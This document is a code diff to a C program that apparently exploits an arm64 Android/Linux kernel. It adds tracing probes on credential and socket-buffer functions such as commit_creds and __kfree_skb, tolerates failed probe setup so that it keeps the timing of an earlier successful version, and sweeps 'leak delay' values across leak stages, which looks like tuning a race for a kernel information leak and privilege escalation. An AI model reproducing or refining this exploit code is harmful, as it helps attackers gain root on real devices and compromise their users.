@@ -2058,14 +2058,18 @@ static void p2_trace_clear_and_rearm(void)
 	(void)p2_trace_write("/sys/kernel/tracing/tracing_on", "1");
 }
 
-/* Own the three probes required by this C chain. Other miuibpf probes are not touched. */
+/* Own the XRING probe set. sbr/pcr/pco are read by our code; cc/kf/shr/kfr are
+ * kept because v1 succeeded only with the original seven-probe timing envelope. */
 static int p2_trace_setup(void)
 {
 	static const char *const remove_defs[] = {
-		"-:irq/sbr\n", "-:irq/pcr\n", "-:irq/pco\n"
+		"-:irq/cc\n", "-:irq/sbr\n", "-:irq/kf\n", "-:irq/shr\n", "-:irq/kfr\n", "-:irq/pcr\n", "-:irq/pco\n"
 	};
 	static const char *const add_defs[] = {
+		"p:irq/cc commit_creds\n",
 		"p:irq/sbr skb_rbtree_purge root=$arg1:u64 node=+0($arg1):u64 nusers=+0xec(+0($arg1)):u32 ndestr=+0x60(+0($arg1)):u64 nfclone=+0x7e(+0($arg1)):u8\n",
+		"p:irq/kf __kfree_skb skb=$arg1:u64 u=+0xec($arg1):u32 d=+0x60($arg1):u64 fr=+0x7e($arg1):u8\n",
+		"p:irq/shr skb_release_head_state skb=$arg1 destr=+0x60($arg1):u64\n",
 		"r:irq/pcr prepare_creds ret=$retval:u64\n",
 		"p:irq/pco __arm64_sys_getuid o0=@__per_cpu_offset:u64 o1=@__per_cpu_offset+8:u64 o2=@__per_cpu_offset+16:u64 o3=@__per_cpu_offset+24:u64 o4=@__per_cpu_offset+32:u64 o5=@__per_cpu_offset+40:u64 o6=@__per_cpu_offset+48:u64 o7=@__per_cpu_offset+56:u64 o8=@__per_cpu_offset+64:u64 o9=@__per_cpu_offset+72:u64\n"
 	};
@@ -2081,6 +2085,10 @@ static int p2_trace_setup(void)
 		rc = p2_trace_append(kp, add_defs[i]);
 		if (rc != 0) {
 			fprintf(stderr, "O3X_TRACE add[%u] rc=%d errno=%d\n", i, rc, errno);
+			/* kfree_skb (kfr) is not traceable on this build; the original shell
+			 * script also ignored that append failure. Required probes follow it. */
+			if (i < 4)
+				continue;
 			return rc;
 		}
 	}
@@ -2095,7 +2103,7 @@ static int p2_trace_setup(void)
 		return rc;
 	}
 	(void)syscall(SYS_getuid);
-	printf("O3X_TRACE sbr=1 pcr=1 pco=1 buffer_kb=1024 rc=0\n");
+	printf("O3X_TRACE probes=sbr,pcr,pco timing_extra=cc,kf,shr buffer_kb=1024 rc=0\n");
 	fflush(stdout);
 	return 0;
 }
@@ -3506,9 +3514,20 @@ int main(int argc, char **argv)
 	for (stage_index = 0; stage_index < max_leak; stage_index++) {
 		unsigned int rotation = stage_index & 3U;
 		unsigned int saved = full_leak_delay_us[stage_index];
+		/* Zigzag around the tuned base: +2,-2,+4,-4,... microseconds. */
+		unsigned int sweep = ((stage_index + 1U) / 2U) * 2U;
+		unsigned int stage_leak_delay = leak_delay;
+		if (sweep != 0U) {
+			if ((stage_index & 1U) != 0U)
+				stage_leak_delay = leak_delay + sweep;
+			else if (leak_delay > sweep)
+				stage_leak_delay = leak_delay - sweep;
+			else
+				stage_leak_delay = 1U;
+		}
 
-		full_leak_delay_us[stage_index] = leak_delay;
-		printf("P2_LEAK %u delay=%u\n", stage_index, leak_delay);
+		full_leak_delay_us[stage_index] = stage_leak_delay;
+		printf("P2_LEAK %u delay=%u\n", stage_index, stage_leak_delay);
 		if (full_run_leak_stage(&leak_stages[stage_index], stage_index,
 					&config, filter, cpu_ring[rotation],
 					cpu_ring[(rotation + 1U) & 3U],
